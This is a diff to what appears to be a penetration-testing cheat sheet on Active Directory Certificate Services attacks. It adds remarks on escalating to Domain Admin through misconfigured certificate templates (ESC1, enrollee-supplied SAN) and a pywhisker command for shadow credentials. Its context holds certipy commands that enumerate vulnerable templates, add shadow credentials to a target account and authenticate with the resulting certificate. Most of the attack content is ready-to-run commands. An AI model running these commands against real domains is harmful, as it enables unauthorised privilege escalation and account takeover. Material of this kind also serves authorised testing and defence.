@@ -28,6 +28,8 @@
 
 ## Enumeration
 
+Active Directory Certificate Services (ADCS) misconfigurations allow privilege escalation to DA without touching LSASS. Certipy now supports ESC1-16. See `offensive-tools/windows/certipy/`.
+
 ```bash
 # certipy (Linux)
 certipy find -u user@domain.local -p pass -dc-ip <dc_ip> -vulnerable -stdout
@@ -73,6 +75,8 @@ remove the test object after the proof.
 ## ESC1 — Enrollee-Supplied SAN
 
 Template allows enrollee to specify Subject Alternative Name → request cert as DA.
+
+Most common misconfiguration: template allows enrollee to specify any SAN (including DA UPN).
 
 **Requirements**: `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` on template + enrollment permission.
 
@@ -252,6 +256,9 @@ certipy shadow auto -u user@domain.local -p pass -account <target_user> -dc-ip <
 certipy shadow add -u user@domain.local -p pass -account <target_user> -dc-ip <dc_ip>
 # → produces <target_user>.pfx
 certipy auth -pfx <target_user>.pfx -domain domain.local -username <target_user> -dc-ip <dc_ip>
+
+# pywhisker — alternative tool
+python3 pywhisker.py -d domain.local -u attacker -p pass --target <target_user> --action add
 ```
 
 ---
